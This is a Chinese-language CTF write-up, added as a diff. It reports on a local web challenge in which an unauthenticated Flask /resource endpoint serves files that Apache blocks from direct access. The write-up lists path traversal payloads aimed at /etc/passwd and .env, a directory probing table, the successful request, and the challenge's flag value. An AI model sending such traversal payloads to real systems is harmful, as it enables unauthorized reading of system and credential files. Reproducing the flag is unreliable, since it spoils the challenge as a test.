@@ -1,0 +1,164 @@
+# 渗透测试执行报告
+
+## 1. 基本信息
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32802/ |
+| 测试类型 | CTF Web 安全挑战 - 文件读取 / 静态资源访问控制绕过 |
+| 执行时间 | 2026-12-08 01:23 - 01:36 UTC+8 |
+| 测试结果 | 成功获取 Flag |
+| Flag 值 | `flag{f2415bf1-1c95-46bd-88fb-14762c7808fa}` |
+
+## 2. 题目描述与目标
+
+题目提示："Looking for a flag?! Usually flags doesn't change... they are kind of static... c'mon try to get that resource!"
+
+核心目标：通过目标 Web 服务暴露的路径或参数，读取以静态文件形式存储的 flag。
+
+## 3. 技术栈识别
+
+| 层级 | 组件 | 版本 | 来源 |
+|------|------|------|------|
+| Web Server | Apache | 2.4.67 (Debian) | HTTP 响应头 Server 字段 |
+| 应用框架 | Python Flask (Werkzeug) | 未明确 | 404/302 响应体 HTML 格式特征 |
+| 前端框架 | Bootstrap | 5.3.0-alpha1 | CSS 文件内容分析 |
+
+## 4. 攻击面分析
+
+### 4.1 已发现端点
+
+| 路径 | 方法 | 状态码 | 说明 |
+|------|------|--------|------|
+| / | GET | 302 | 重定向至 /login |
+| /login | GET | 200 | 登录页面，表单含 username/password |
+| /login | POST | 302 | 认证失败重定向，无 Set-Cookie |
+| /resource | GET | 200 | 文件读取端点，filename 参数可控 |
+| /static/ | GET | 403 | 目录列表禁止 |
+| /static/css/style.css | GET | 200 | 登录页样式文件 |
+
+### 4.2 /resource 端点行为特征
+
+- 接受 `filename` 查询参数，相对于 `/static/` 目录解析路径
+- 仅接受 GET 方法（POST 返回 405）
+- 无需认证（无 Cookie 即可访问）
+- 对包含 `../` 或绝对路径的输入返回 404（路径规范化或白名单过滤）
+- 对同目录或子目录文件名直接返回文件内容（Content-Type: application/octet-stream）
+
+## 5. 执行过程与结果
+
+### 5.1 阶段一：资产侦察与端点发现
+
+通过爬虫和手动请求确认了目标暴露的端点集合，关键发现 `/resource?filename=css/bootstrap.min.css` 返回 200，确认存在文件读取能力且无需认证。
+
+### 5.2 阶段二：路径遍历测试
+
+对 `/resource?filename=` 参数发起 8 个遍历 Payload：
+
+| Payload | 状态码 | 结果 |
+|---------|--------|------|
+| ../flag.txt | 404 | 被拦截 |
+| ../flag | 404 | 被拦截 |
+| ../../flag.txt | 404 | 被拦截 |
+| ../../flag | 404 | 被拦截 |
+| /etc/passwd | 404 | 被拦截 |
+| ../.env | 404 | 被拦截 |
+| ../secret | 404 | 被拦截 |
+| ../key | 404 | 被拦截 |
+
+结论：应用层对 filename 参数做了路径规范化或目录白名单限制，阻止了所有跳出 `/static/` 根目录的遍历尝试。
+
+### 5.3 阶段三：目录枚举与 Flag 文件定位
+
+对 12 个候选路径发起直接 HTTP 探测：
+
+| 路径 | 状态码 | 含义 |
+|------|--------|------|
+| /static/flag | 403 | 文件存在，Apache 拒绝直接访问 |
+| /static/css/flag | 403 | 文件存在，Apache 拒绝直接访问 |
+| /static/flag.txt | 404 | 不存在 |
+| /static/.flag | 404 | 不存在 |
+| /static/flag.php | 404 | 不存在 |
+| /static/css/flag.txt | 404 | 不存在 |
+| /static/css/.flag | 404 | 不存在 |
+| /flag.txt | 404 | 不存在 |
+| /flag | 404 | 不存在 |
+| /.flag | 404 | 不存在 |
+| /secret.txt | 404 | 不存在 |
+| /key.txt | 404 | 不存在 |
+
+关键发现：`/static/flag` 文件物理存在（Apache 返回 403 而非 404 证明文件在磁盘上），但 Web 服务器层面拒绝直接 HTTP 访问。
+
+### 5.4 阶段四：认证机制分析
+
+- POST /login（admin/admin）返回 302 重定向至 /login，无 Set-Cookie，认证失败
+- /resource 端点仅接受 GET（POST 返回 405），GET 无 Cookie 即返回 200
+- 结论：/resource 不依赖认证，flag 获取无需登录态
+
+### 5.5 阶段五：Flag 获取
+
+基于"文件存在于 /static/ 目录 + /resource 以 /static/ 为 base 目录 + /resource 无需认证"三项证据，发起请求：
+
+```
+GET http://127.0.0.1:32802/resource?filename=flag HTTP/1.1
+Host: 127.0.0.1:32802
+```
+
+响应：
+
+```
+HTTP/1.1 200 OK
+Server: Apache/2.4.67 (Debian)
+Last-Modified: Sun, 31 May 2026 04:25:36 GMT
+Content-Disposition: inline; filename=flag
+Cache-Control: no-cache
+ETag: "1780201536.0-42-2145194261"
+Content-Type: application/octet-stream
+Content-Length: 42
+
+flag{f2415bf1-1c95-46bd-88fb-14762c7808fa}
+```
+
+### 5.6 对照验证
+
+| 请求 | 状态码 | 结果 |
+|------|--------|------|
+| /resource?filename=flag | 200 | 返回 flag 内容 |
+| /resource?filename=./flag | 200 | 返回相同 flag 内容 |
+| /resource?filename=/static/flag | 404 | 绝对路径被拒绝 |
+
+## 6. 攻击链总结
+
+```
+/static/flag 文件存在 (Apache 403 确认物理存在)
+        |
+        v
+Apache 配置拒绝直接 HTTP 访问 /static/ 下的非 css 文件
+        |
+        v
+Flask 应用层 /resource 端点以 /static/ 为 base 目录直接读取文件
+        |
+        v
+/resource 无需认证 + 无需路径遍历（flag 在 base 目录内）
+        |
+        v
+GET /resource?filename=flag → 200 → Flag 获取成功
+```
+
+## 7. 漏洞分析
+
+### 7.1 漏洞类型
+
+Web 服务器与应用层访问控制不一致导致的文件读取绕过。
+
+### 7.2 根因
+
+Apache 配置层（`/static/` 目录的访问控制）与 Flask 应用层（`/resource` 端点的文件读取逻辑）存在信任边界断裂。Apache 正确拒绝了直接访问 `/static/flag`，但 Flask 应用层的 `/resource` 端点未继承相同的访问控制策略，允许通过 `filename` 参数读取 `/static/` 目录下的任意文件。
+
+### 7.3 影响
+
+攻击者可在未认证状态下读取 `/static/` 目录下的任意文件，包括本应受 Apache 保护的非公开资源。
+
+## 8. 结论
+
+本次渗透测试成功获取 Flag：`flag{f2415bf1-1c95-46bd-88fb-14762c7808fa}`。攻击路径为通过 `/resource?filename=flag` 利用应用层文件读取绕过 Web 服务器的目录访问控制，无需路径遍历、编码绕过或认证绕过。题目提示 "static...resource" 精确指向此攻击链。
